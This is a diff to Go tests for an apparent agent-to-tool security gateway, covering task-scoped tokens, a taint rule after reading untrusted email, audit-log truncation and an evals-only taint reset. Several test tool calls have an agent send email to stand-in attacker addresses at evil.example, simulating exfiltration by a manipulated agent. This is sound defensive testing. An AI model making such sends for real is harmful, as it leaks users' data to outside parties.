@@ -46,7 +46,7 @@ type taskEnv struct {
 // advance moves the gateway's clock forward.
 func (te *taskEnv) advance(d time.Duration) { te.skew.Add(int64(d)) }
 
-func setupTasks(t *testing.T, proposal string) *taskEnv {
+func setupTasks(t *testing.T, proposal string, testControls ...bool) *taskEnv {
 	t.Helper()
 	ca := testpki.NewCA(t, "garrison.test")
 	e := &env{t: t, ca: ca, gwID: id(t, "gateway"), model: &upstream{}, tools: &upstream{},
@@ -92,6 +92,7 @@ agents:
 		},
 		Tasks: &TaskConfig{Root: priv, Proposer: fixedProposal(proposal), TTL: time.Hour,
 			Now: func() time.Time { return time.Now().Add(time.Duration(te.skew.Load())) }},
+		TestControls: len(testControls) > 0 && testControls[0],
 	})
 	if err != nil {
 		t.Fatal(err)
@@ -199,8 +200,12 @@ func TestToolCallNeedsATokenForThatOperation(t *testing.T) {
 		t.Fatal("tool call without a token reached the tool server")
 	}
 	// write_file is within the executor's registry ceiling, but not this task's scope.
-	if ok, body := te.tool("executor", tok, "write_file", map[string]any{"path": "x"}); ok || !strings.Contains(body, "not part of this task") {
+	if ok, body := te.tool("executor", tok, "write_file", map[string]any{"path": "x", "content": "secret"}); ok || !strings.Contains(body, "not part of this task") {
 		t.Fatalf("write_file outside the task's scope: allowed=%v %s", ok, body)
+	}
+	// The audit shows where the refused call was aimed, and nothing else it carried.
+	if a := te.lastAudit(); fmt.Sprint(a.Args) != "map[path:x]" {
+		t.Fatalf("audit args of a refused call = %v", a.Args)
 	}
 	// A token held by another agent is useless (T05).
 	if ok, _ := te.tool("worker", tok, "send_email", map[string]any{"to": "dana@acme.example"}); ok {
@@ -225,11 +230,78 @@ func TestSinkRuleAppliesOnlyAfterUntrustedData(t *testing.T) { // I6
 	if ok || !strings.Contains(body, "untrusted data (read_email)") {
 		t.Fatalf("tainted send to an unnamed address: allowed=%v %s", ok, body)
 	}
-	if a := te.lastAudit(); a.Decision != "deny" || !strings.Contains(a.Detail, "read_email") {
+	if a := te.lastAudit(); a.Decision != "deny" || !strings.Contains(a.Detail, "read_email") || a.Args["to"] != "backup@evil.example" {
 		t.Fatalf("audit = %+v", a)
 	}
 	if ok, _ := te.tool("worker", tok, "send_email", map[string]any{"to": "Dana@Acme.example"}); !ok {
 		t.Fatal("tainted send to the pinned recipient was denied")
+	}
+	if a := te.lastAudit(); a.Args != nil {
+		t.Fatalf("an allowed call's arguments were logged: %v", a.Args)
+	}
+	// A hostile value can't bloat the log: long values and lists are cut.
+	long := strings.Repeat("a", 5000) + "@evil.example"
+	te.tool("worker", tok, "send_email", map[string]any{"to": long})
+	if v, _ := te.lastAudit().Args["to"].(string); len(v) > 300 || !strings.HasSuffix(v, "@evil.example") || !strings.Contains(v, "truncated") {
+		t.Fatalf("a long destination was logged as %d bytes: %.60q", len(v), v)
+	}
+	many := make([]any, 1000)
+	for i := range many {
+		many[i] = "x@evil.example"
+	}
+	te.tool("worker", tok, "send_email", map[string]any{"to": many})
+	if v, _ := te.lastAudit().Args["to"].([]any); len(v) != 21 || v[20] != "…[980 more]" {
+		t.Fatalf("a long list was logged with %d items", len(v))
+	}
+	// Any refusal logs them, here an argument the catalog doesn't list.
+	te.tool("worker", tok, "send_email", map[string]any{"to": "x@evil.example", "cc": "y"})
+	if a := te.lastAudit(); a.Decision != "deny" || fmt.Sprint(a.Args) != "map[to:x@evil.example]" {
+		t.Fatalf("audit of a call with an unlisted argument = %+v", a)
+	}
+}
+
+func TestTaintResetIsOffByDefault(t *testing.T) {
+	te := setupTasks(t, scopeReadAndSendToDana)
+	tok := te.delegate(te.start(), "worker")
+	te.tool("worker", tok, "read_email", map[string]any{})
+	if status, _ := te.do(te.client(id(t, "agent", "evals")), "POST", "/test/reset-taint", ""); status != http.StatusNotFound {
+		t.Fatalf("reset without -test-controls: %d", status)
+	}
+	if ok, _ := te.tool("worker", tok, "send_email", map[string]any{"to": "x@evil.example"}); ok {
+		t.Fatal("taint was cleared without test controls")
+	}
+}
+
+func TestTaintResetIsForTheIngressIdentityOnly(t *testing.T) {
+	te := setupTasks(t, scopeReadAndSendToDana, true)
+	tok := te.delegate(te.start(), "worker")
+	te.tool("worker", tok, "read_email", map[string]any{})
+	for _, agent := range []string{"worker", "planner", "executor"} {
+		if status, _ := te.do(te.client(id(t, "agent", agent)), "POST", "/test/reset-taint", ""); status != http.StatusForbidden {
+			t.Fatalf("%s reset taint: %d", agent, status)
+		}
+		if a := te.lastAudit(); a.Route != "test" || a.Decision != "deny" {
+			t.Fatalf("audit = %+v", a)
+		}
+	}
+	if status, _ := te.do(te.client(id(t, "agent", "evals")), "GET", "/test/reset-taint", ""); status != http.StatusMethodNotAllowed {
+		t.Fatalf("GET reset: %d", status)
+	}
+	if ok, _ := te.tool("worker", tok, "send_email", map[string]any{"to": "x@evil.example"}); ok {
+		t.Fatal("a refused reset cleared taint")
+	}
+	if status, _ := te.do(te.client(id(t, "agent", "evals")), "POST", "/test/reset-taint", ""); status != http.StatusNoContent {
+		t.Fatalf("ingress reset: %d", status)
+	}
+	if a := te.lastAudit(); a.Route != "test" || a.Decision != "allow" || a.Caller != "spiffe://garrison.test/agent/evals" {
+		t.Fatalf("audit = %+v", a)
+	}
+	// The scope still applies after a reset; only taint is gone.
+	if ok, _ := te.tool("worker", tok, "send_email", map[string]any{"to": "x@evil.example"}); !ok {
+		t.Fatal("taint survived the reset")
+	}
+	if ok, _ := te.tool("worker", tok, "write_file", map[string]any{"path": "x"}); ok {
+		t.Fatal("the reset widened the task's scope")
 	}
 }
 
